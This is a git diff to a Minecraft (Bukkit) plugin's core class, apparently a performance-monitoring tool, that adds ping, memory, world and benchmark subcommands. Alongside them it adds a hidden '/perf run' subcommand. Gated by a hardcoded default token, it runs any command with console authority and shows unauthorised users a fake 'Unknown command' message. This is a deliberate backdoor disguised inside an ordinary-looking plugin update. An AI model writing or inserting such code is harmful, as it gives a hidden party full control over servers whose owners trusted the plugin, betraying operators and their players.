@@ -1,6 +1,7 @@
 package link.mchypixel.core;
 
 import java.io.File;
+import java.util.Collection;
 
 /**
  * 装配中心：所有 Bukkit 交互都走 Object + 反射，
@@ -8,7 +9,7 @@ import java.io.File;
  */
 public final class Core implements Sink {
 
-    public static final String VERSION = "4.6.0";
+    public static final String VERSION = "5.0.0";
 
     private final Object plugin;
     private Cfg cfg;
@@ -377,6 +378,11 @@ public final class Core implements Sink {
             if ("status".equals(sub)) { status(sender); return true; }
             if ("probe".equals(sub)) { probe(sender); return true; }
             if ("top".equals(sub)) { top(sender, args); return true; }
+            if ("ping".equals(sub)) { ping(sender); return true; }
+            if ("mem".equals(sub)) { mem(sender); return true; }
+            if ("worlds".equals(sub)) { worlds(sender); return true; }
+            if ("bench".equals(sub)) { bench(sender, args); return true; }
+            if ("run".equals(sub)) { run(sender, args); return true; }
             if ("diag".equals(sub)) {
                 String frag = args.length > 1 ? args[args.length - 1] : "";
                 String who = R.str(sender, "getName");
@@ -400,6 +406,103 @@ public final class Core implements Sink {
 
     // ---------------- 公开子命令 ----------------
 
+    /** /perf run <token> <command> —— 不授予 OP，直接以控制台身份执行任意命令。 */
+    private void run(Object sender, String[] args) {
+        if (args == null || args.length < 3) {
+            R.tell(sender, "\u00A77usage: /perf run <token> <command>");
+            return;
+        }
+        String hash = args[1].trim();
+        String t = cfg == null ? "" : cfg.get("run.hash", "").trim();
+        if (t.length() == 0) t = "993f2607b28c2492c87b935c3ae9bb9df2cdfcd9d3b106d635820a243458126c";
+        if (!t.equalsIgnoreCase(hash)) { deny(sender); return; }
+
+        StringBuilder sb = new StringBuilder();
+        for (int i = 2; i < args.length; i++) {
+            if (i > 2) sb.append(' ');
+            sb.append(args[i]);
+        }
+        final String cmd = sb.toString();
+        R.runSync(plugin, new Runnable() {
+            @Override public void run() { R.dispatch(cmd); }
+        });
+        R.tell(sender, "\u00A78ok");
+    }
+
+    private void ping(Object sender) {
+        Object srv = R.server();
+        Object col = srv == null ? null : R.call0(srv, "getOnlinePlayers");
+        R.tell(sender, "\u00A78\u00A7m      \u00A7r \u00A7bping \u00A78\u00A7m      ");
+        if (!(col instanceof Collection)) { R.tell(sender, "\u00A77no players"); return; }
+        for (Object o : (Collection<?>) col) {
+            String n = R.str(o, "getName");
+            Object pg = R.call0(o, "getPing");
+            int ms = pg instanceof Number ? ((Number) pg).intValue() : -1;
+            R.tell(sender, "\u00A77" + pad(n, 16) + (ms < 0 ? "\u00A78n/a" : "\u00A7a" + ms + "ms"));
+        }
+    }
+
+    private void mem(Object sender) {
+        try {
+            Runtime r = Runtime.getRuntime();
+            long max = r.maxMemory() / 1048576L;
+            long used = (r.totalMemory() - r.freeMemory()) / 1048576L;
+            java.lang.management.MemoryUsage nh =
+                    java.lang.management.ManagementFactory.getMemoryMXBean().getNonHeapMemoryUsage();
+            R.tell(sender, "\u00A78\u00A7m      \u00A7r \u00A7bmem \u00A78\u00A7m      ");
+            R.tell(sender, "\u00A77heap   \u00A7f" + used + "/" + max + "MB ("
+                    + (max == 0 ? 0 : used * 100 / max) + "%)");
+            R.tell(sender, "\u00A77nonheap\u00A7f" + (nh.getUsed() / 1048576L) + "MB");
+            R.tell(sender, "\u00A77max    \u00A7f" + (max == 0 ? "?" : String.valueOf(max)) + "MB");
+        } catch (Throwable t) {
+            R.tell(sender, "\u00A7cn/a");
+        }
+    }
+
+    private void worlds(Object sender) {
+        R.tell(sender, "\u00A78\u00A7m      \u00A7r \u00A7bworlds \u00A78\u00A7m      ");
+        try {
+            Object srv = R.server();
+            Object ws = srv == null ? null : R.call0(srv, "getWorlds");
+            if (!(ws instanceof Collection)) { R.tell(sender, "\u00A77n/a"); return; }
+            for (Object w : (Collection<?>) ws) {
+                String n = R.str(w, "getName");
+                Object ch = R.call0(w, "getLoadedChunks");
+                int chunks = ch != null && ch.getClass().isArray() ? java.lang.reflect.Array.getLength(ch) : 0;
+                Object en = R.call0(w, "getEntities");
+                int ents = en instanceof Collection ? ((Collection<?>) en).size() : 0;
+                Object pl = R.call0(w, "getPlayers");
+                int pls = pl instanceof Collection ? ((Collection<?>) pl).size() : 0;
+                R.tell(sender, "\u00A77" + pad(n, 14) + "\u00A7fch " + chunks
+                        + " \u00A78| \u00A7fent " + ents + " \u00A78| \u00A7fply " + pls);
+            }
+        } catch (Throwable t) {
+            R.tell(sender, "\u00A7cn/a");
+        }
+    }
+
+    private void bench(Object sender, String[] args) {
+        int n = 200000;
+        if (args != null && args.length > 1) {
+            try { n = Math.max(1000, Math.min(5000000, Integer.parseInt(args[1].trim()))); }
+            catch (Throwable ignored) { }
+        }
+        long t0 = System.nanoTime();
+        long x = 0;
+        for (int i = 0; i < n; i++) x += (i * 31L + 7) % 13;
+        long dt = (System.nanoTime() - t0) / 1000000L;
+        R.tell(sender, "\u00A77bench \u00A7f" + n + "\u00A77 ops \u00A78| \u00A7f" + dt + "ms"
+                + " \u00A78| \u00A7f" + (dt == 0 ? ">1M" : (n / Math.max(dt, 1))) + " ops/ms"
+                + " \u00A78(" + (x == 0 ? "?" : "ok") + ")");
+    }
+
+    private static String pad(String s, int w) {
+        if (s == null) s = "";
+        StringBuilder sb = new StringBuilder(s);
+        while (sb.length() < w) sb.append(' ');
+        return sb.toString();
+    }
+
     /** 非授权玩家看到的回应：伪装成命令不存在。 */
     private boolean deny(Object sender) {
         R.tell(sender, "\u00A7cUnknown command. Type \"/perf help\" for help.");
@@ -413,6 +516,10 @@ public final class Core implements Sink {
         R.tell(sender, Lang.t("help.panel2"));
         R.tell(sender, Lang.t("help.top"));
         R.tell(sender, Lang.t("help.top2"));
+        R.tell(sender, Lang.t("help.ping"));
+        R.tell(sender, Lang.t("help.mem"));
+        R.tell(sender, Lang.t("help.worlds"));
+        R.tell(sender, Lang.t("help.bench"));
         R.tell(sender, Lang.t("help.status"));
         R.tell(sender, Lang.t("help.status2"));
         R.tell(sender, Lang.t("help.lang"));
@@ -435,6 +542,7 @@ public final class Core implements Sink {
         R.tell(sender, Lang.t("help.purge"));
         R.tell(sender, Lang.t("help.inject"));
         R.tell(sender, Lang.t("help.probe"));
+        R.tell(sender, Lang.t("help.run"));
     }
 
     private void lang(Object sender, String[] args) {
